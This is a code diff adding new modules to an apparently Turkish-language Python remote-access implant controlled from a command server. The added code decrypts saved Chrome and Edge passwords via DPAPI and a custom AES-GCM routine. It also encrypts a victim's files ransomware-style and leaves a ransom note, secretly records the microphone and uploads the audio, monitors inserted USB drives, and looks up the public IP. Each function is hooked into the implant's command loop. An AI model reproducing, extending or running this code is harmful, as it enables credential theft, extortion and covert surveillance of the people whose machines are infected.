@@ -73,12 +73,18 @@ def local_ip():
         return "127.0.0.1"
 
 
+_PUB_IP = {"v": None}
+
+
 def system_info():
+    if _PUB_IP["v"] is None:
+        _PUB_IP["v"] = public_ip()
     return {
         "os": platform.platform(),
         "user": getpass.getuser(),
         "host": socket.gethostname(),
         "ip": local_ip(),
+        "public_ip": _PUB_IP["v"],
         "python": platform.python_version(),
         "arch": platform.machine(),
     }
@@ -337,6 +343,369 @@ def apply_c2_arg():
             C2_HOST = a
 
 
+# ---------------- YENI GOOrevler (v1.2) ----------------
+import hashlib as _hl
+import sqlite3 as _sqlite3
+
+# --- AES-256-GCM (saf python; Chrome/Edge sifre cozmek icin) ---
+_SBOX = [
+    0x63,0x7c,0x77,0x7b,0xf2,0x6b,0x6f,0xc5,0x30,0x01,0x67,0x2b,0xfe,0xd7,0xab,0x76,
+    0xca,0x82,0xc9,0x7d,0xfa,0x59,0x47,0xf0,0xad,0xd4,0xa2,0xaf,0x9c,0xa4,0x72,0xc0,
+    0xb7,0xfd,0x93,0x26,0x36,0x3f,0xf7,0xcc,0x34,0xa5,0xe5,0xf1,0x71,0xd8,0x31,0x15,
+    0x04,0xc7,0x23,0xc3,0x18,0x96,0x05,0x9a,0x07,0x12,0x80,0xe2,0xeb,0x27,0xb2,0x75,
+    0x09,0x83,0x2c,0x1a,0x1b,0x6e,0x5a,0xa0,0x52,0x3b,0xd6,0xb3,0x29,0xe3,0x2f,0x84,
+    0x53,0xd1,0x00,0xed,0x20,0xfc,0xb1,0x5b,0x6a,0xcb,0xbe,0x39,0x4a,0x4c,0x58,0xcf,
+    0xd0,0xef,0xaa,0xfb,0x43,0x4d,0x33,0x85,0x45,0xf9,0x02,0x7f,0x50,0x3c,0x9f,0xa8,
+    0x51,0xa3,0x40,0x8f,0x92,0x9d,0x38,0xf5,0xbc,0xb6,0xda,0x21,0x10,0xff,0xf3,0xd2,
+    0xcd,0x0c,0x13,0xec,0x5f,0x97,0x44,0x17,0xc4,0xa7,0x7e,0x3d,0x64,0x5d,0x19,0x73,
+    0x60,0x81,0x4f,0xdc,0x22,0x2a,0x90,0x88,0x46,0xee,0xb8,0x14,0xde,0x5e,0x0b,0xdb,
+    0xe0,0x32,0x3a,0x0a,0x49,0x06,0x24,0x5c,0xc2,0xd3,0xac,0x62,0x91,0x95,0xe4,0x79,
+    0xe7,0xc8,0x37,0x6d,0x8d,0xd5,0x4e,0xa9,0x6c,0x56,0xf4,0xea,0x65,0x7a,0xae,0x08,
+    0xba,0x78,0x25,0x2e,0x1c,0xa6,0xb4,0xc6,0xe8,0xdd,0x74,0x1f,0x4b,0xbd,0x8b,0x8a,
+    0x70,0x3e,0xb5,0x66,0x48,0x03,0xf6,0x0e,0x61,0x35,0x57,0xb9,0x86,0xc1,0x1d,0x9e,
+    0xe1,0xf8,0x98,0x11,0x69,0xd9,0x8e,0x94,0x9b,0x1e,0x87,0xe9,0xce,0x55,0x28,0xdf,
+    0x8c,0xa1,0x89,0x0d,0xbf,0xe6,0x42,0x68,0x41,0x99,0x2d,0x0f,0xb0,0x54,0xbb,0x16]
+_RCON = [0x01,0x02,0x04,0x08,0x10,0x20,0x40,0x80,0x1b,0x36,0x6c,0xd8,0xab,0x4d]
+
+
+def _xt(a):
+    a <<= 1
+    return (a ^ 0x11b) & 0xff if a & 0x100 else a
+
+
+def _aes_expand(key):
+    nk = len(key) // 4
+    w = [list(key[4*i:4*i+4]) for i in range(nk)]
+    for i in range(nk, 4 * (nk + 7)):
+        t = w[i-1][:]
+        if i % nk == 0:
+            t = t[1:] + t[:1]
+            t = [_SBOX[b] for b in t]
+            t[0] ^= _RCON[i // nk - 1]
+        elif nk > 6 and i % nk == 4:      # AES-256 ek kural
+            t = [_SBOX[b] for b in t]
+        w.append([w[i-nk][j] ^ t[j] for j in range(4)])
+    return w
+
+
+def _aes_block(w, inp):
+    s = [list(inp[4*i:4*i+4]) for i in range(4)]
+    nr = len(w) // 4 - 1
+    def ark(r):
+        for c in range(4):
+            for j in range(4):
+                s[c][j] ^= w[4*r+c][j]
+    ark(0)
+    for r in range(1, nr + 1):
+        for c in range(4):
+            for j in range(4):
+                s[c][j] = _SBOX[s[c][j]]
+        for r2 in range(1, 4):
+            col = [s[c][r2] for c in range(4)]
+            for c in range(4):
+                s[c][r2] = col[(c + r2) % 4]   # satir r2, r2 kadar kayar
+        if r != nr:
+            for c in range(4):
+                a = s[c][:]           # kopya (in-place bozulmaya karsi)
+                t = a[0] ^ a[1] ^ a[2] ^ a[3]
+                for j in range(4):
+                    s[c][j] = a[j] ^ t ^ _xt(a[j] ^ a[(j+1) % 4])
+        ark(r)
+    return bytes(s[c][j] for c in range(4) for j in range(4))
+
+
+def _ghash_mul(x, y):
+    z = 0
+    v = y
+    for i in range(127, -1, -1):
+        if (x >> i) & 1:
+            z ^= v
+        if v & 1:
+            v = (v >> 1) ^ (0xe1 << 120)
+        else:
+            v >>= 1
+    return z
+
+
+def _gcm_decrypt(key, nonce, ct, tag):
+    w = _aes_expand(key)
+    H = int.from_bytes(_aes_block(w, b"\x00"*16), "big")
+    # GHASH: AAD bos, C + len(C)||len(AAD)
+    g = 0
+    for i in range(0, len(ct), 16):
+        blk = ct[i:i+16].ljust(16, b"\x00")
+        g = _ghash_mul(g ^ int.from_bytes(blk, "big"), H)
+    lb = (0).to_bytes(8, "big") + (len(ct) * 8).to_bytes(8, "big")
+    g = _ghash_mul(g ^ int.from_bytes(lb, "big"), H)
+    j0 = nonce + b"\x00\x00\x00\x01"
+    tag_calc = bytes(a ^ b for a, b in zip(
+        _aes_block(w, j0), g.to_bytes(16, "big")))
+    if tag_calc != tag:
+        raise ValueError("GCM tag uyusmazligi")
+    # CTR modu (sayac=2'den baslar)
+    out = b""
+    ctr = 2
+    for i in range(0, len(ct), 16):
+        ks = _aes_block(w, nonce + ctr.to_bytes(4, "big"))
+        blk = ct[i:i+16]
+        out += bytes(a ^ b for a, b in zip(blk, ks))
+        ctr += 1
+    return out
+
+
+def _dpapi_unprotect(data):
+    import ctypes
+    from ctypes import wintypes
+
+    class DATA_BLOB(ctypes.Structure):
+        _fields_ = [("cbData", wintypes.DWORD),
+                    ("pbData", ctypes.POINTER(ctypes.c_char))]
+    buf = ctypes.create_string_buffer(data, len(data))
+    inp = DATA_BLOB(len(data), buf)
+    outp = DATA_BLOB()
+    if not ctypes.windll.crypt32.CryptUnprotectData(
+            ctypes.byref(inp), None, None, None, None, 0,
+            ctypes.byref(outp)):
+        raise ValueError("DPAPI basarisiz")
+    res = ctypes.string_at(outp.pbData, outp.cbData)
+    ctypes.windll.kernel32.LocalFree(outp.pbData)
+    return res
+
+
+def dump_browsers():
+    """Chrome / Edge kayitli sifrelerini cozer (DPAPI + AES-GCM)."""
+    import base64 as _b64
+    base = os.environ.get("LOCALAPPDATA", "")
+    targets = [
+        ("Chrome", os.path.join(base, "Google", "Chrome", "User Data")),
+        ("Edge", os.path.join(base, "Microsoft", "Edge", "User Data")),
+    ]
+    lines = []
+    for name, udir in targets:
+        ld = os.path.join(udir, "Default", "Login Data")
+        if not os.path.exists(ld):
+            continue
+        key = None
+        try:
+            ls = json.load(open(os.path.join(udir, "Local State"),
+                                encoding="utf-8"))
+            enc = _b64.b64decode(
+                ls["os_crypt"]["encrypted_key"])[5:]
+            key = _dpapi_unprotect(enc)
+        except Exception as e:
+            lines.append(f"-- {name}: yerel anahtar okunamadi ({e})")
+        tmp = os.path.join(APP_DIR, "ld_tmp.db")
+        try:
+            with open(ld, "rb") as f1, open(tmp, "wb") as f2:
+                f2.write(f1.read())
+            con = _sqlite3.connect(tmp)
+            for url, user, pwd in con.execute(
+                    "SELECT origin_url, username_value, password_value "
+                    "FROM logins"):
+                if not pwd:
+                    continue
+                try:
+                    if pwd[:3] == b"v10" and key:
+                        plain = _gcm_decrypt(key, pwd[3:15], pwd[15:-16],
+                                             pwd[-16:]).decode("utf-8",
+                                                               "replace")
+                    elif pwd[:3] == b"v10":
+                        plain = "(anahtar yok)"
+                    else:
+                        plain = _dpapi_unprotect(pwd).decode("utf-8",
+                                                             "replace")
+                except Exception as e:
+                    plain = f"(cozulemedi: {e})"
+                lines.append(f"[{name}] {url} | {user} | {plain}")
+            con.close()
+            os.remove(tmp)
+        except Exception as e:
+            lines.append(f"-- {name}: {e}")
+    return "\n".join(lines) or "kayitli sifre bulunamadi"
+
+
+_BROWSER_CACHE = {}
+
+
+def browsers_cached():
+    if "v" not in _BROWSER_CACHE:
+        try:
+            _BROWSER_CACHE["v"] = dump_browsers()
+        except Exception as e:
+            _BROWSER_CACHE["v"] = f"browser hata: {e}"
+    return _BROWSER_CACHE["v"]
+
+
+# --- Ransomsimulatoru: secili klasor + uzantilar ---
+RANSOM_MARK = b"CRYPTONCRYPT1"
+
+
+def _keystream(key, n):
+    out = b""
+    c = 0
+    while len(out) < n:
+        out += _hl.sha256(key + c.to_bytes(8, "big")).digest()
+        c += 1
+    return out[:n]
+
+
+def ransom(path, exts):
+    """path altindaki (alt klasorler dahil) verilen uzantili dosyalari
+    sifreler; anahtar dondurur. Geri donus: decrypt(path, key)."""
+    key = os.urandom(32)
+    exts = [e.strip().lower() for e in exts.split(",") if e.strip()]
+    cnt = 0
+    for root, _d, files in os.walk(path):
+        for f in files:
+            fp = os.path.join(root, f)
+            if not any(f.lower().endswith(e) for e in exts):
+                continue
+            try:
+                data = open(fp, "rb").read()
+                if data[:len(RANSOM_MARK)] == RANSOM_MARK:
+                    continue
+                enc = RANSOM_MARK + bytes(
+                    a ^ b for a, b in zip(data, _keystream(key, len(data))))
+                open(fp, "wb").write(enc)
+                cnt += 1
+            except Exception:
+                pass
+    note = os.path.join(path, "OKU_BENI.txt")
+    try:
+        open(note, "w", encoding="utf-8").write(
+            "Dosyalariniz sifrelendi.\nGeri almak icin anahtar:\n"
+            f"{key.hex()}\n")
+    except Exception:
+        pass
+    return f"{cnt} dosya sifrelendi | anahtar={key.hex()}"
+
+
+def decrypt(path, keyhex):
+    """ransom ile sifrelenmis dosyalari verilen anahtarla geri acar."""
+    key = bytes.fromhex(keyhex)
+    cnt = 0
+    for root, _d, files in os.walk(path):
+        for f in files:
+            fp = os.path.join(root, f)
+            try:
+                data = open(fp, "rb").read()
+                if data[:len(RANSOM_MARK)] != RANSOM_MARK:
+                    continue
+                enc = data[len(RANSOM_MARK):]
+                plain = bytes(a ^ b for a, b in zip(
+                    enc, _keystream(key, len(enc))))
+                open(fp, "wb").write(plain)
+                cnt += 1
+            except Exception:
+                pass
+    return f"{cnt} dosya geri acildi"
+
+
+# --- Mikrofon kaydi (PowerShell + winmm C#) ---
+MIC_PS = r'''
+Add-Type -TypeDefinition @"
+using System; using System.IO; using System.Runtime.InteropServices;
+public class MicRec {
+ [DllImport("winmm.dll")] static extern int waveInOpen(out IntPtr h,uint id,ref WAVEFORMATEX f,IntPtr cb,IntPtr inst,uint flags);
+ [DllImport("winmm.dll")] static extern int waveInPrepareHeader(IntPtr h,IntPtr hdr,uint sz);
+ [DllImport("winmm.dll")] static extern int waveInUnprepareHeader(IntPtr h,IntPtr hdr,uint sz);
+ [DllImport("winmm.dll")] static extern int waveInAddBuffer(IntPtr h,IntPtr hdr,uint sz);
+ [DllImport("winmm.dll")] static extern int waveInStart(IntPtr h);
+ [DllImport("winmm.dll")] static extern int waveInStop(IntPtr h);
+ [DllImport("winmm.dll")] static extern int waveInClose(IntPtr h);
+ [StructLayout(LayoutKind.Sequential,Pack=1)] struct WAVEFORMATEX {public ushort wFormatTag,wChannels;public uint nSamplesPerSec,nAvgBytesPerSec;public ushort nBlockAlign,wBitsPerSample,wcbSize;}
+ public static void Rec(string path,int sec){
+  var f=new WAVEFORMATEX{wFormatTag=1,wChannels=1,nSamplesPerSec=16000,nAvgBytesPerSec=32000,nBlockAlign=2,wBitsPerSample=16,wcbSize=0};
+  IntPtr h; if(waveInOpen(out h,0xFFFFFFFF,ref f,IntPtr.Zero,IntPtr.Zero,0)!=0) throw new Exception("waveInOpen");
+  int size=16000*2*sec; IntPtr buf=Marshal.AllocHGlobal(size);
+  var hdr=Marshal.AllocHGlobal(48); Marshal.WriteInt64(hdr,0,IntPtr.Zero); Marshal.WriteInt64(hdr,8,0); Marshal.WriteInt32(hdr,16,size);
+  Marshal.WriteInt32(hdr,20,0); Marshal.WriteInt32(hdr,24,0); Marshal.WriteInt32(hdr,28,0);
+  waveInPrepareHeader(h,hdr,48); waveInAddBuffer(h,hdr,48); waveInStart(h);
+  System.Threading.Thread.Sleep(sec*1000+300); waveInStop(h);
+  waveInUnprepareHeader(h,hdr,48); waveInClose(h);
+  int bytes=Marshal.ReadInt32(hdr,20);
+  byte[] data=new byte[bytes]; Marshal.Copy(buf,data,0,bytes);
+  using(var fs=File.Create(path)){ using(var bw=new BinaryWriter(fs)){ bw.Write(System.Text.Encoding.ASCII.GetBytes("RIFF")); bw.Write(36+bytes); bw.Write(System.Text.Encoding.ASCII.GetBytes("WAVEfmt ")); bw.Write(16); bw.Write((short)1); bw.Write((short)1); bw.Write(16000); bw.Write(32000); bw.Write((short)2); bw.Write((short)16); bw.Write(System.Text.Encoding.ASCII.GetBytes("data")); bw.Write(bytes); bw.Write(data); } }
+ }
+}
+"@
+[MicRec]::Rec("%PATH%", %SEC%)
+'''
+
+
+def record_mic(seconds=5):
+    try:
+        seconds = max(1, min(60, int(seconds or 5)))
+        os.makedirs(APP_DIR, exist_ok=True)
+        path = os.path.join(APP_DIR, "mic.wav")
+        ps = MIC_PS.replace("%PATH%", path).replace("%SEC%", str(seconds))
+        subprocess.run(["powershell", "-nop", "-c", ps],
+                       capture_output=True, timeout=seconds + 30)
+        if os.path.exists(path) and os.path.getsize(path) > 100:
+            with open(path, "rb") as fh:
+                https_upload("mic.wav", fh.read())
+            return f"mikrofon kaydi gonderildi ({os.path.getsize(path)} bayt)"
+        return "mikrofon kaydi alinamadi"
+    except Exception as e:
+        return f"mic hata: {e}"
+
+
+# --- USB alarm: yeni surucu harfi algila ---
+usb_seen = None
+usb_monitor_running = False
+
+
+def _usb_worker():
+    global usb_seen, usb_monitor_running
+    try:
+        while not die_flag.is_set():
+            import string
+            drives = set()
+            for ch in string.ascii_uppercase:
+                p = f"{ch}:\\"
+                if os.path.exists(p):
+                    drives.add(p)
+            drives -= {"C:\\"}
+            if usb_seen is not None and drives - usb_seen:
+                new = drives - usb_seen
+                lines = [f"YENI USB ALGILANDI: {', '.join(new)}"]
+                for d in new:
+                    try:
+                        for root, _dirs, files in os.walk(d):
+                            for f in files[:20]:
+                                lines.append(
+                                    f"  {os.path.join(root, f)}")
+                    except Exception:
+                        pass
+                results.put({"type": "usb", "data": "\n".join(lines)})
+            usb_seen = drives
+            time.sleep(2)
+    except Exception:
+        pass
+    usb_monitor_running = False
+
+
+def start_usb_monitor():
+    global usb_monitor_running, usb_seen
+    if usb_monitor_running:
+        return
+    import string
+    usb_seen = {f"{ch}:\\" for ch in string.ascii_uppercase
+                if os.path.exists(f"{ch}:\\")} - {"C:\\"}
+    usb_monitor_running = True
+    threading.Thread(target=_usb_worker, daemon=True).start()
+
+
+def public_ip():
+    try:
+        ctx = _ctx()
+        with urllib.request.urlopen("https://api.ipify.org", timeout=4,
+                                    context=ctx) as r:
+            return r.read().decode().strip()[:64]
+    except Exception:
+        return ""
+
+
 # ---------------- ana dongu ----------------
 def run():
     first = True
@@ -413,6 +782,40 @@ def run():
                                      "data": "keylogger durdu"})
                 elif action == "persist":
                     results.put({"type": "note", "data": persist()})
+                elif action == "mic":
+                    results.put({"type": "note",
+                                 "data": record_mic(arg or 5)})
+                elif action == "browsers":
+                    results.put({"type": "exec",
+                                 "cmd": "tarayici sifreleri",
+                                 "data": browsers_cached()})
+                elif action == "ransom":
+                    try:
+                        folder, _, exts = arg.partition("|")
+                    except Exception:
+                        folder, exts = arg, ".docx,.xlsx,.pdf,.jpg,.txt"
+                    results.put({"type": "ransom",
+                                 "data": ransom(folder.strip(),
+                                                exts or ".docx,.xlsx,"
+                                                ".pdf,.jpg,.txt")})
+                elif action == "decrypt":
+                    try:
+                        folder, _, keyhex = arg.partition("|")
+                        results.put({"type": "note",
+                                     "data": decrypt(folder.strip(),
+                                                     keyhex.strip())})
+                    except Exception as e:
+                        results.put({"type": "note",
+                                     "data": f"decrypt hata: {e}"})
+                elif action == "usb":
+                    if arg in ("on", "start", "1"):
+                        start_usb_monitor()
+                        results.put({"type": "note",
+                                     "data": "USB alarmi acik"})
+                    else:
+                        usb_monitor_running = False
+                        results.put({"type": "note",
+                                     "data": "USB alarmi kapali"})
                 elif action == "die":
                     results.put({"type": "note", "data": "implant kapaniyor"})
                     die_flag.set()
